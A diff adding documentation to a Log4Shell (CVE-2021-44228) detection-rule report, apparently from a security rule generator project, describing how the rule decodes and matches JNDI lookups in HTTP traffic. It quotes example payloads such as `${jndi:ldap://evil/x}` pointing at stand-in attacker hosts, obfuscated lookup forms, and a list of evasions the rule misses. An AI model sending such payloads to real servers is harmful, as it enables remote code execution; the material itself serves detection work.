@@ -7,6 +7,29 @@ Detects a `${jndi:<scheme>:` lookup (also obfuscated, URL-encoded, or base64 in 
 ## How the attack works and how the rule detects it
 Log4j 2.0-beta9..2.15.0 resolves `${...}` lookups inside logged strings; an attacker puts `${jndi:ldap://evil/x}` in any field the app logs (URI, User-Agent, X-Api-Version, Authorization, body) and the server fetches and runs attacker code. Obfuscations such as `${${::-j}ndi:...}` or `${${lower:j}...}` are resolved by Log4j itself, so a plain string match misses them. Rule 230 is a single-packet THEN rule (delay 0): event 1 calls `em_log4shell_jndi(tcp.p_payload, tcp.payload_len)`, a bounded allocation-free function that URL-decodes + lower-cases, resolves `${lower:x}`, `${upper:x}`, `${name:-x}` innermost-first, then looks for `${jndi:` followed by ldap/ldaps/rmi/dns/iiop/corba/nis/nds/http(s) and ':'; it also decodes the Authorization: Basic value and re-runs the pipeline. Event 2 `(ip.src != ip.dst)` prints the addresses.
 
+## How the attack works and how the rule detects it (added on 2026-11-27, after the run)
+
+_Added for [#62](https://github.com/luongnv89/security-rule-generator/issues/62), after the run: written from the rule files and this report, with sources limited to those already recorded in the repository. Each rule file gained a matching `Attack:` / `Signal:` / `Sources:` header comment; no rule logic changed._
+
+### Rule 230 — Log4Shell (CVE-2021-44228) JNDI lookup in HTTP
+
+**Attack.** The attacker sends a request in which a field the server logs (URI, User-Agent, X-Api-Version, Referer, Cookie, Authorization or the body) holds a Log4j lookup such as `${jndi:ldap://attacker/x}`. A vulnerable log4j-core (2.0-beta9 to 2.15.0) expands the lookup when it logs the string, connects to the attacker's LDAP or RMI server and loads and runs the class it returns. Attackers hide the word `jndi` with nested lookups that Log4j itself resolves (`${::-j}`, `${lower:J}`, `${env:X:-}`) and with percent-encoding, so a fixed string match misses them.
+
+**Signal.** In the first 4096 bytes of a cleartext TCP segment on any port: `${jndi:` followed by a scheme and `:` (ldap, ldaps, rmi, dns, iiop, corba, nis, nds, http, https), after percent-decoding, lower-casing and resolving the obfuscating lookups; the same test runs on the base64-decoded value of an `Authorization: Basic` header. It is distinctive because ordinary requests carry no JNDI lookup to a remote naming service, while look-alikes such as `${user}`, `${HOME:-/root}`, `${lower:ABC}`, `${java:version}` or the word "jndi" do not resolve to one (crafted benign flows: 0 alerts). The rule does not check direction: the attack travels client to server, but a server response that echoes the lookup would match too.
+
+**Rule logic.** A single-packet ATTACK property, `THEN` with delay 0 s. Event 1 is `#em_log4shell_jndi(tcp.p_payload, tcp.payload_len) == 1`, an allocation-free function on stack buffers: if the segment holds `$` or `%24`, it decodes `%XX` once and lower-cases, resolves `${lower:x}`, `${upper:x}`, `${name:-x}` innermost-first (stack of 64 levels; `${jndi:...}` kept) and searches `${jndi:<scheme>:`. It then looks for `Authorization: Basic ` (any case, one space), base64-decodes the value (standard alphabet, up to 1024 bytes) and runs the same pipeline. Event 2 `(ip.src != ip.dst)` prints the addresses. The rule and the report agree.
+
+**Look-alikes.** Scanning `tcp.p_payload` makes the rule fire on non-HTTP TCP and on any cleartext packet that quotes `${jndi:ldap:`, such as a security blog page (report, not tested). Benign coverage: two benign HTTP pcaps (one crafted) and the 37-pcap check suite, no unexplained alert.
+
+**Evasions.** Missed (report): a payload split across segments or past the first 4096 bytes, TLS, double percent-encoding, and `${base64:..}`, `${date:..}`, `${ctx:..}`, `${sys:..}` obfuscation. Nesting deeper than 64 levels stops the resolution (not tested). Only 10 of the roughly 60 public evasion pcaps were run (all alerted); ldaps captures and most EV variants were not run.
+
+**Sources.**
+- Attack: https://logging.apache.org/log4j/2.x/security.html — Apache Log4j security page for CVE-2021-44228 and the fixed versions.
+- Attack: https://www.cve.org/CVERecord?id=CVE-2021-44228 — CVE record: attacker-controlled log text makes Log4j load code from LDAP and other JNDI endpoints.
+- Attack: https://github.com/nhnghia/log4shell-pcaps — public pcaps of each carrier field and evasion form (EV0–EV8) the attack uses.
+- Detection: none found — searched: the run's report and research, landing-page/data/attack-references.json
+
+
 ## Checks
 | Check | Command / evidence | Observed | Status |
 |---|---|---|---|
